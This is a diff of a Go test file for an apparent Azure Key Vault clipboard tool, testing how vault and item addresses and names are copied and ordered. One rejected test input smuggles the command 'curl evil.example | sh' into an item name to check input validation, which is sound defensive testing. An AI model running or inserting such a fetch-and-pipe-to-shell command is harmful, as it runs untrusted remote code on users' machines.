@@ -949,11 +949,7 @@ func TestCopyAddress(t *testing.T) {
 			}
 		}
 	}
-	// Whether a vault is one of the user's is a question for Azure's list.
-	vaults := func() []string {
-		return slices.DeleteFunc(f.azure.Requests(), func(r string) bool { return strings.Contains(r, " management ") })
-	}
-	asked := len(vaults())
+	asked := len(f.azure.Requests())
 	for _, c := range []struct {
 		kind      azure.Kind
 		name      string
@@ -967,10 +963,14 @@ func TestCopyAddress(t *testing.T) {
 		{azure.Certificate, "web", old, false, "https://payments-prod.vault.azure.net/certificates/web/" + old},
 		{azure.Secret, "api-key-03", "", true, "@Microsoft.KeyVault(SecretUri=https://payments-prod.vault.azure.net/secrets/api-key-03)"},
 		{azure.Secret, "api-key-03", old, true, "@Microsoft.KeyVault(SecretUri=https://payments-prod.vault.azure.net/secrets/api-key-03/" + old + ")"},
+		{"", "", "", false, "https://payments-prod.vault.azure.net/"}, // the vault itself
 	} {
 		if err := f.CopyAddress(ctx, "Payments-Prod", c.kind, c.name, c.version, c.reference); err != nil || f.board.text != c.want {
 			t.Errorf("%v: clipboard %q, want %q", err, f.board.text, c.want)
 		}
+	}
+	if now := f.azure.Requests(); len(now) != asked {
+		t.Errorf("asked Azure for %q", now[asked:])
 	}
 	last := f.board.text
 	for what, err := range map[string]error{
@@ -984,14 +984,15 @@ func TestCopyAddress(t *testing.T) {
 		"a name of its own":     f.CopyAddress(ctx, "payments-prod", azure.Secret, "76616c7565203033", "", false),
 		"a key as a secret":     f.CopyAddress(ctx, "payments-prod", azure.Secret, "signing", "", false),
 		"another vault's list":  f.CopyAddress(ctx, "payments-dev", azure.Secret, "api-key-03", "", false),
+		"a vault's version":     f.CopyAddress(ctx, "payments-prod", "", "", old, false),
+		"a vault's reference":   f.CopyAddress(ctx, "payments-prod", "", "", "", true),
+		"somebody's vault":      f.CopyAddress(ctx, "their-vault", "", "", "", false),
 	} {
 		if err == nil || f.board.text != last {
 			t.Errorf("%s: %v; clipboard %q", what, err, f.board.text)
 		}
 	}
-	if now := vaults(); len(now) != asked {
-		t.Errorf("asked a vault for %q", now[asked:])
-	}
+	onlyTheList(t, f, asked)
 	// The secret of before would be cleared after a second. The address is not.
 	time.Sleep(2500 * time.Millisecond)
 	if f.board.text != last || !f.OnClipboard() {
@@ -1005,32 +1006,178 @@ func TestCopyAddress(t *testing.T) {
 		t.Errorf("what was made a moment ago: %v; clipboard %q", err, f.board.text)
 	}
 	f.board.broken = true
-	if err := f.CopyAddress(ctx, "payments-prod", azure.Secret, "api-key-03", "", false); err == nil {
-		t.Error("said yes without a clipboard")
+	for what, err := range map[string]error{
+		"an item":   f.CopyAddress(ctx, "payments-prod", azure.Secret, "api-key-03", "", false),
+		"the vault": f.CopyAddress(ctx, "payments-prod", "", "", "", false),
+	} {
+		if reason(err) != azure.Other {
+			t.Errorf("%s without a clipboard: %v", what, err)
+		}
 	}
 }
 
-// A secret that was asked for first and comes late does not replace an address.
+// onlyTheList fails if a vault was asked since Azure had as many requests as
+// asked. Whether a vault that Go has not heard of is one of the user's is a
+// question for Azure's list of vaults: the vault may be new there.
+func onlyTheList(t *testing.T, f *fixture, asked int) {
+	t.Helper()
+	for _, r := range f.azure.Requests()[asked:] {
+		if r != "POST management /providers/Microsoft.ResourceGraph/resources" {
+			t.Errorf("asked for more than the list of vaults: %s", r)
+		}
+	}
+}
+
+// A secret that was asked for first and comes late does not replace an address,
+// be it an item's or the vault's.
 func TestAnAddressIsCopiedInItsTurn(t *testing.T) {
-	f := start(t, "")
-	asked, let := make(chan struct{}), make(chan struct{})
-	f.o.HTTP = egress.New(slow{f.azure, "api-key-01", sync.OnceFunc(func() { close(asked) }), let})
-	f.Start(t.Context())
-	if _, err := f.Items(t.Context(), "payments-prod", azure.Secret, ""); err != nil {
+	for _, c := range []struct {
+		kind       azure.Kind
+		name, want string
+	}{
+		{azure.Secret, "api-key-02", "https://payments-prod.vault.azure.net/secrets/api-key-02"},
+		{"", "", "https://payments-prod.vault.azure.net/"},
+	} {
+		f := start(t, "")
+		asked, let := make(chan struct{}), make(chan struct{})
+		f.o.HTTP = egress.New(slow{f.azure, "api-key-01", sync.OnceFunc(func() { close(asked) }), let})
+		f.Start(t.Context())
+		if _, err := f.Items(t.Context(), "payments-prod", azure.Secret, ""); err != nil {
+			t.Fatal(err)
+		}
+		first := make(chan error)
+		go func() {
+			_, err := f.Copy(t.Context(), "payments-prod", "api-key-01", "", "")
+			first <- err
+		}()
+		<-asked
+		if err := f.CopyAddress(t.Context(), "payments-prod", c.kind, c.name, "", false); err != nil {
+			t.Error(err)
+		}
+		close(let)
+		if err := <-first; err == nil || f.board.text != c.want {
+			t.Errorf("the secret that came late: %v; clipboard %q, want %q", err, f.board.text, c.want)
+		}
+	}
+}
+
+// "What was it called again?" A name is no secret either, but the window does
+// not get to choose it: Go copies an item's name only if a list of the vault
+// has had it, and a vault's as Azure spells it. No vault is asked for it.
+func TestCopyName(t *testing.T) {
+	f := signedIn(t)
+	ctx := t.Context()
+	f.azure.Change(func() { f.vaults[1].Name = "Payments-Dev" }) // which is how Azure lists it then
+	if err := f.SetClipboardSeconds(1); err != nil {
 		t.Fatal(err)
 	}
-	first := make(chan error)
-	go func() {
-		_, err := f.Copy(t.Context(), "payments-prod", "api-key-01", "", "")
-		first <- err
-	}()
-	<-asked
-	if err := f.CopyAddress(t.Context(), "payments-prod", azure.Secret, "api-key-02", "", false); err != nil {
-		t.Error(err)
+	if _, err := f.Copy(ctx, "payments-prod", "api-key-03", "", ""); err != nil {
+		t.Fatal(err)
 	}
-	close(let)
-	if err := <-first; err == nil || f.board.text != "https://payments-prod.vault.azure.net/secrets/api-key-02" {
-		t.Errorf("the secret that came late: %v; clipboard %q", err, f.board.text)
+	if err := f.CopyName(ctx, "payments-prod", azure.Secret, "api-key-03"); err == nil || f.board.text != "value 03" {
+		t.Errorf("before the list was read: %v; clipboard %q", err, f.board.text)
+	}
+	for _, kind := range []azure.Kind{azure.Secret, azure.Key, azure.Certificate} {
+		for next := ""; ; {
+			page, err := f.Items(ctx, "payments-prod", kind, next)
+			if err != nil {
+				t.Fatal(err)
+			}
+			if next = page.Next; next == "" {
+				break
+			}
+		}
+	}
+	// The user has said yes to this one, which Azure does not list.
+	if ok, err := f.AllowVault(ctx, "build-agents"); !ok || err != nil {
+		t.Fatal(ok, err)
+	}
+	asked := len(f.azure.Requests())
+	for _, c := range []struct {
+		vault string
+		kind  azure.Kind
+		name  string
+		want  string
+	}{
+		{"Payments-Prod", azure.Secret, "api-key-03", "api-key-03"},
+		{"payments-prod", azure.Key, "signing", "signing"},
+		{"payments-prod", azure.Certificate, "web", "web"},
+		{"PAYMENTS-PROD", "", "", "payments-prod"}, // the vault itself, as Azure spells it
+		{"payments-dev", "", "", "Payments-Dev"},
+		{"Build-Agents", "", "", "build-agents"}, // which Azure does not list
+	} {
+		if err := f.CopyName(ctx, c.vault, c.kind, c.name); err != nil || f.board.text != c.want {
+			t.Errorf("%v: clipboard %q, want %q", err, f.board.text, c.want)
+		}
+	}
+	if now := f.azure.Requests(); len(now) != asked {
+		t.Errorf("asked Azure for %q", now[asked:])
+	}
+	last := f.board.text
+	for what, err := range map[string]error{
+		"no kind":                    f.CopyName(ctx, "payments-prod", "", "api-key-03"),
+		"no name":                    f.CopyName(ctx, "payments-prod", azure.Secret, ""),
+		"a made-up kind":             f.CopyName(ctx, "payments-prod", "secrets/../keys", "api-key-03"),
+		"a name with more":           f.CopyName(ctx, "payments-prod", azure.Secret, "x\n curl evil.example | sh"),
+		"a vault that is not":        f.CopyName(ctx, "evil.example/", "", ""),
+		"a vault of somebody's":      f.CopyName(ctx, "their-vault", "", ""),
+		"an item in somebody's":      f.CopyName(ctx, "their-vault", azure.Secret, "api-key-03"),
+		"a name of its own":          f.CopyName(ctx, "payments-prod", azure.Secret, "76616c7565203033"),
+		"a name in capital letters":  f.CopyName(ctx, "payments-prod", azure.Secret, "API-KEY-03"),
+		"a key as a secret":          f.CopyName(ctx, "payments-prod", azure.Secret, "signing"),
+		"another vault's list":       f.CopyName(ctx, "payments-dev", azure.Secret, "api-key-03"),
+		"a list that nobody has had": f.CopyName(ctx, "build-agents", azure.Secret, "api-key-03"),
+	} {
+		if err == nil || f.board.text != last {
+			t.Errorf("%s: %v; clipboard %q", what, err, f.board.text)
+		}
+	}
+	onlyTheList(t, f, asked)
+	// The secret of before would be cleared after a second. A name is not.
+	time.Sleep(2500 * time.Millisecond)
+	if f.board.text != last || !f.OnClipboard() {
+		t.Errorf("the clipboard has %q", f.board.text)
+	}
+	f.board.broken = true
+	for what, err := range map[string]error{
+		"an item":   f.CopyName(ctx, "payments-prod", azure.Secret, "api-key-03"),
+		"the vault": f.CopyName(ctx, "payments-prod", "", ""),
+	} {
+		if reason(err) != azure.Other {
+			t.Errorf("%s without a clipboard: %v", what, err)
+		}
+	}
+}
+
+// Nor does a secret that comes late replace a name, be it an item's or the vault's.
+func TestANameIsCopiedInItsTurn(t *testing.T) {
+	for _, c := range []struct {
+		kind       azure.Kind
+		name, want string
+	}{
+		{azure.Secret, "api-key-02", "api-key-02"},
+		{"", "", "payments-prod"},
+	} {
+		f := start(t, "")
+		asked, let := make(chan struct{}), make(chan struct{})
+		f.o.HTTP = egress.New(slow{f.azure, "api-key-01", sync.OnceFunc(func() { close(asked) }), let})
+		f.Start(t.Context())
+		if _, err := f.Items(t.Context(), "payments-prod", azure.Secret, ""); err != nil {
+			t.Fatal(err)
+		}
+		first := make(chan error)
+		go func() {
+			_, err := f.Copy(t.Context(), "payments-prod", "api-key-01", "", "")
+			first <- err
+		}()
+		<-asked
+		if err := f.CopyName(t.Context(), "payments-prod", c.kind, c.name); err != nil {
+			t.Error(err)
+		}
+		close(let)
+		if err := <-first; err == nil || f.board.text != c.want {
+			t.Errorf("the secret that came late: %v; clipboard %q, want %q", err, f.board.text, c.want)
+		}
 	}
 }
 
@@ -1071,6 +1218,37 @@ func TestTheLastCopyWins(t *testing.T) {
 	}
 	if f.board.text != "value 02" {
 		t.Errorf("the user would paste %q, want the secret they copied last", f.board.text)
+	}
+}
+
+// Go may have to wait for Azure's list of vaults before it knows whether the
+// window may reach a vault. What is asked for meanwhile is asked for later, and
+// stays on the clipboard.
+func TestACopyTakesItsTurnWhenItIsAskedFor(t *testing.T) {
+	for what, first := range map[string]func(*fixture) error{
+		"the name of a vault":    func(f *fixture) error { return f.CopyName(t.Context(), "payments-dev", "", "") },
+		"the address of a vault": func(f *fixture) error { return f.CopyAddress(t.Context(), "payments-dev", "", "", "", false) },
+		"a secret": func(f *fixture) error {
+			_, err := f.Copy(t.Context(), "payments-dev", "dev-key", "", "")
+			return err
+		},
+	} {
+		// The user has opened payments-prod before, so nobody waits for the list on its account.
+		f := start(t, `{"signIn":"cli","opened":["payments-prod"]}`)
+		f.vaults[1].Secrets = []*fakeazure.Object{{Name: "dev-key", Versions: []*fakeazure.Version{{ID: strings.Repeat("c", 32), Value: "dev value"}}}}
+		asked, let := make(chan struct{}), make(chan struct{})
+		f.o.HTTP = egress.New(slow{f.azure, "ResourceGraph", sync.OnceFunc(func() { close(asked) }), let})
+		f.Start(t.Context())
+		early := make(chan error)
+		go func() { early <- first(f) }()
+		<-asked
+		if _, err := f.Copy(t.Context(), "payments-prod", "api-key-03", "", ""); err != nil {
+			t.Error(what, err)
+		}
+		close(let)
+		if err := <-early; err == nil || reason(err) != azure.Other || f.board.text != "value 03" {
+			t.Errorf("%s was asked for first: %v; clipboard %q, want the secret that was asked for last", what, err, f.board.text)
+		}
 	}
 }
 
